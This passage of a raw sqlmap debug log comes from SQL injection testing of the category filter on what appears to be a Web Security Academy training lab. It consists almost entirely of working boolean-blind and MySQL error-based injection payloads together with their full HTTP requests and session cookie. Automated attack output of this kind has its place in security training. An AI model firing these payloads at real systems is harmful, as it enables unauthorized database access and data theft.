+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:38:14] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:38:14] [PAYLOAD] Gifts' AND 2746=(SELECT (CASE WHEN ((SELECT CODE(NULL)) IS NULL) THEN 2746 ELSE (SELECT 9649 UNION SELECT 2585) END))-- VnQd
+[12:38:14] [TRAFFIC OUT] HTTP request [#71]:
+GET /filter?category=Gifts%27%20AND%202746%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20CODE%28NULL%29%29%20IS%20NULL%29%20THEN%202746%20ELSE%20%28SELECT%209649%20UNION%20SELECT%202585%29%20END%29%29--%20VnQd HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:38:15] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:38:15] [PAYLOAD] Gifts' AND 8693=(SELECT (CASE WHEN ((SELECT PARSENAME(NULL,NULL)) IS NULL) THEN 8693 ELSE (SELECT 1966 UNION SELECT 1934) END))-- vLcX
+[12:38:15] [TRAFFIC OUT] HTTP request [#72]:
+GET /filter?category=Gifts%27%20AND%208693%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20PARSENAME%28NULL%2CNULL%29%29%20IS%20NULL%29%20THEN%208693%20ELSE%20%28SELECT%201966%20UNION%20SELECT%201934%29%20END%29%29--%20vLcX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:38:16] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:38:16] [PAYLOAD] Gifts' AND 6129=(SELECT (CASE WHEN ((SELECT IFNULL(QUARTER(NULL),NULL XOR NULL)) IS NULL) THEN 6129 ELSE (SELECT 6670 UNION SELECT 4842) END))-- -
+[12:38:16] [TRAFFIC OUT] HTTP request [#73]:
+GET /filter?category=Gifts%27%20AND%206129%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%20IFNULL%28QUARTER%28NULL%29%2CNULL%20XOR%20NULL%29%29%20IS%20NULL%29%20THEN%206129%20ELSE%20%28SELECT%206670%20UNION%20SELECT%204842%29%20END%29%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:38:16] [PAYLOAD] Gifts' AND 2891=(SELECT (CASE WHEN ((SELECT 0x4b6c586c)='lgSO') THEN 2891 ELSE (SELECT 8203 UNION SELECT 6926) END))-- -
+[12:38:16] [TRAFFIC OUT] HTTP request [#74]:
+GET /filter?category=Gifts%27%20AND%202891%3D%28SELECT%20%28CASE%20WHEN%20%28%28SELECT%200x4b6c586c%29%3D%27lgSO%27%29%20THEN%202891%20ELSE%20%28SELECT%208203%20UNION%20SELECT%206926%29%20END%29%29--%20- HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:38:17] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:38:17] [INFO] heuristic (extended) test shows that the back-end DBMS could be 'MySQL' 
+it looks like the back-end DBMS is 'MySQL'. Do you want to skip test payloads specific for other DBMSes? [Y/n] Y
+[12:38:17] [DEBUG] used the default behavior, running in batch mode
+for the remaining tests, do you want to include all tests for 'MySQL' extending provided level (3) and risk (2) values? [Y/n] Y
+[12:38:17] [DEBUG] used the default behavior, running in batch mode
+[12:38:17] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (subquery - comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (MySQL comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (NOT - MySQL comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'AND boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'OR boolean-based blind - WHERE or HAVING clause (Microsoft Access comment)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL RLIKE boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (ELT)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL AND boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL OR boolean-based blind - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL AND boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL OR boolean-based blind - WHERE or HAVING clause (CAST)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle AND boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle OR boolean-based blind - WHERE or HAVING clause (CTXSYS.DRITHSX.SN)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'SQLite AND boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'SQLite OR boolean-based blind - WHERE or HAVING clause (JSON)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (MAKE_SET - original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (ELT - original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL boolean-based blind - Parameter replace (bool*int - original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Parameter replace (GENERATE_SERIES - original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Informix boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Parameter replace (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (DUAL - original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Boolean-based blind - Parameter replace (CASE - original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - ORDER BY clause (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft Access boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - ORDER BY, GROUP BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'IBM DB2 boolean-based blind - ORDER BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'IBM DB2 boolean-based blind - ORDER BY clause (original value)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'HAVING boolean-based blind - WHERE, GROUP BY clause' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'MySQL >= 5.0 boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'PostgreSQL boolean-based blind - Stacked queries (GENERATE_SERIES)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Stacked queries (IF)' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft SQL Server/Sybase boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Oracle boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'Microsoft Access boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[12:38:17] [DEBUG] skipping test 'SAP MaxDB boolean-based blind - Stacked queries' because the payload for boolean-based blind has already been identified
+[12:38:17] [INFO] testing 'MySQL >= 5.6 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (GTID_SUBSET)'
+[12:38:17] [PAYLOAD] Gifts' AND GTID_SUBSET(CONCAT(0x717a767a71,(SELECT (ELT(7187=7187,1))),0x71786b7071),7187)-- yzRW
+[12:38:17] [TRAFFIC OUT] HTTP request [#75]:
+GET /filter?category=Gifts%27%20AND%20GTID_SUBSET%28CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%287187%3D7187%2C1%29%29%29%2C0x71786b7071%29%2C7187%29--%20yzRW HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:38:18] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:38:18] [INFO] testing 'MySQL >= 5.6 OR error-based - WHERE or HAVING clause (GTID_SUBSET)'
+[12:38:18] [PAYLOAD] Gifts' OR GTID_SUBSET(CONCAT(0x717a767a71,(SELECT (ELT(1062=1062,1))),0x71786b7071),1062)-- ODIu
+[12:38:18] [TRAFFIC OUT] HTTP request [#76]:
+GET /filter?category=Gifts%27%20OR%20GTID_SUBSET%28CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%281062%3D1062%2C1%29%29%29%2C0x71786b7071%29%2C1062%29--%20ODIu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:00] [DEBUG] SSL connection error occurred for 'PROTOCOL_TLS_CLIENT' ('ConnectionRefusedError: Connection refused')
+[12:39:08] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:08] [INFO] testing 'MySQL >= 8.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (UUID_TO_BIN)'
+[12:39:08] [PAYLOAD] Gifts' AND 1423=UUID_TO_BIN(CONCAT(0x717a767a71,(SELECT (ELT(1423=1423,1))),0x71786b7071))-- hGjR
+[12:39:08] [TRAFFIC OUT] HTTP request [#77]:
+GET /filter?category=Gifts%27%20AND%201423%3DUUID_TO_BIN%28CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%281423%3D1423%2C1%29%29%29%2C0x71786b7071%29%29--%20hGjR HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:09] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:09] [INFO] testing 'MySQL >= 8.0 OR error-based - WHERE or HAVING clause (UUID_TO_BIN)'
+[12:39:09] [PAYLOAD] Gifts' OR 4350=UUID_TO_BIN(CONCAT(0x717a767a71,(SELECT (ELT(4350=4350,1))),0x71786b7071))-- iPvj
+[12:39:09] [TRAFFIC OUT] HTTP request [#78]:
+GET /filter?category=Gifts%27%20OR%204350%3DUUID_TO_BIN%28CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%284350%3D4350%2C1%29%29%29%2C0x71786b7071%29%29--%20iPvj HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:09] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:09] [INFO] testing 'MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[12:39:09] [PAYLOAD] Gifts' AND EXTRACTVALUE(2506,CONCAT(0x5c,0x717a767a71,(SELECT (ELT(2506=2506,1))),0x71786b7071))-- dYed
+[12:39:09] [TRAFFIC OUT] HTTP request [#79]:
+GET /filter?category=Gifts%27%20AND%20EXTRACTVALUE%282506%2CCONCAT%280x5c%2C0x717a767a71%2C%28SELECT%20%28ELT%282506%3D2506%2C1%29%29%29%2C0x71786b7071%29%29--%20dYed HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:10] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:10] [INFO] testing 'MySQL >= 5.1 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)'
+[12:39:10] [PAYLOAD] Gifts' OR EXTRACTVALUE(5340,CONCAT(0x5c,0x717a767a71,(SELECT (ELT(5340=5340,1))),0x71786b7071))-- RUYt
+[12:39:10] [TRAFFIC OUT] HTTP request [#80]:
+GET /filter?category=Gifts%27%20OR%20EXTRACTVALUE%285340%2CCONCAT%280x5c%2C0x717a767a71%2C%28SELECT%20%28ELT%285340%3D5340%2C1%29%29%29%2C0x71786b7071%29%29--%20RUYt HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:11] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:11] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (BIGINT UNSIGNED)'
+[12:39:11] [PAYLOAD] Gifts' AND (SELECT 2*(IF((SELECT * FROM (SELECT CONCAT(0x717a767a71,(SELECT (ELT(5672=5672,1))),0x71786b7071,0x78))s), 8446744073709551610, 8446744073709551610)))-- cVlX
+[12:39:11] [TRAFFIC OUT] HTTP request [#81]:
+GET /filter?category=Gifts%27%20AND%20%28SELECT%202%2A%28IF%28%28SELECT%20%2A%20FROM%20%28SELECT%20CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%285672%3D5672%2C1%29%29%29%2C0x71786b7071%2C0x78%29%29s%29%2C%208446744073709551610%2C%208446744073709551610%29%29%29--%20cVlX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:11] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:11] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (BIGINT UNSIGNED)'
+[12:39:11] [PAYLOAD] Gifts' OR (SELECT 2*(IF((SELECT * FROM (SELECT CONCAT(0x717a767a71,(SELECT (ELT(7170=7170,1))),0x71786b7071,0x78))s), 8446744073709551610, 8446744073709551610)))-- ucYm
+[12:39:11] [TRAFFIC OUT] HTTP request [#82]:
+GET /filter?category=Gifts%27%20OR%20%28SELECT%202%2A%28IF%28%28SELECT%20%2A%20FROM%20%28SELECT%20CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%287170%3D7170%2C1%29%29%29%2C0x71786b7071%2C0x78%29%29s%29%2C%208446744073709551610%2C%208446744073709551610%29%29%29--%20ucYm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:12] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:12] [INFO] testing 'MySQL >= 5.5 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXP)'
+[12:39:12] [PAYLOAD] Gifts' AND EXP(~(SELECT * FROM (SELECT CONCAT(0x717a767a71,(SELECT (ELT(6528=6528,1))),0x71786b7071,0x78))x))-- ShAA
+[12:39:12] [TRAFFIC OUT] HTTP request [#83]:
+GET /filter?category=Gifts%27%20AND%20EXP%28~%28SELECT%20%2A%20FROM%20%28SELECT%20CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%286528%3D6528%2C1%29%29%29%2C0x71786b7071%2C0x78%29%29x%29%29--%20ShAA HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:12] [INFO] testing 'MySQL >= 5.5 OR error-based - WHERE or HAVING clause (EXP)'
+[12:39:12] [PAYLOAD] Gifts' OR EXP(~(SELECT * FROM (SELECT CONCAT(0x717a767a71,(SELECT (ELT(3338=3338,1))),0x71786b7071,0x78))x))-- ReXR
+[12:39:12] [TRAFFIC OUT] HTTP request [#84]:
+GET /filter?category=Gifts%27%20OR%20EXP%28~%28SELECT%20%2A%20FROM%20%28SELECT%20CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%283338%3D3338%2C1%29%29%29%2C0x71786b7071%2C0x78%29%29x%29%29--%20ReXR HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:13] [INFO] testing 'MySQL >= 5.7.8 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (JSON_KEYS)'
+[12:39:13] [PAYLOAD] Gifts' AND JSON_KEYS((SELECT CONVERT((SELECT CONCAT(0x717a767a71,(SELECT (ELT(3337=3337,1))),0x71786b7071)) USING utf8)))-- tmXl
+[12:39:13] [TRAFFIC OUT] HTTP request [#85]:
+GET /filter?category=Gifts%27%20AND%20JSON_KEYS%28%28SELECT%20CONVERT%28%28SELECT%20CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%283337%3D3337%2C1%29%29%29%2C0x71786b7071%29%29%20USING%20utf8%29%29%29--%20tmXl HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:14] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:14] [INFO] testing 'MySQL >= 5.7.8 OR error-based - WHERE or HAVING clause (JSON_KEYS)'
+[12:39:14] [PAYLOAD] Gifts' OR JSON_KEYS((SELECT CONVERT((SELECT CONCAT(0x717a767a71,(SELECT (ELT(4229=4229,1))),0x71786b7071)) USING utf8)))-- DIAy
+[12:39:14] [TRAFFIC OUT] HTTP request [#86]:
+GET /filter?category=Gifts%27%20OR%20JSON_KEYS%28%28SELECT%20CONVERT%28%28SELECT%20CONCAT%280x717a767a71%2C%28SELECT%20%28ELT%284229%3D4229%2C1%29%29%29%2C0x71786b7071%29%29%20USING%20utf8%29%29%29--%20DIAy HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:15] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[12:39:15] [INFO] testing 'MySQL >= 5.0 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
+[12:39:15] [PAYLOAD] Gifts' AND (SELECT 6789 FROM(SELECT COUNT(*),CONCAT(0x717a767a71,(SELECT (ELT(6789=6789,1))),0x71786b7071,FLOOR(RAND(0)*2))x FROM INFORMATION_SCHEMA.PLUGINS GROUP BY x)a)-- jRHV
+[12:39:15] [TRAFFIC OUT] HTTP request [#87]:
+GET /filter?category=Gifts%27%20AND%20%28SELECT%206789%20FROM%28SELECT%20COUNT%28%2A%29%2CCONCAT%280x717a767a71%2C%28SELECT%20%28ELT%286789%3D6789%2C1%29%29%29%2C0x71786b7071%2CFLOOR%28RAND%280%29%2A2%29%29x%20FROM%20INFORMATION_SCHEMA.PLUGINS%20GROUP%20BY%20x%29a%29--%20jRHV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net/filter
+Cookie: session=7QDHzjfWREr2h7mQHMce27uMd8eRCHCi
+Host: 0a3e0053043a9ae7801ebc82002300d8.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[12:39:19] [INFO] testing 'MySQL >= 5.0 OR error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (FLOOR)'
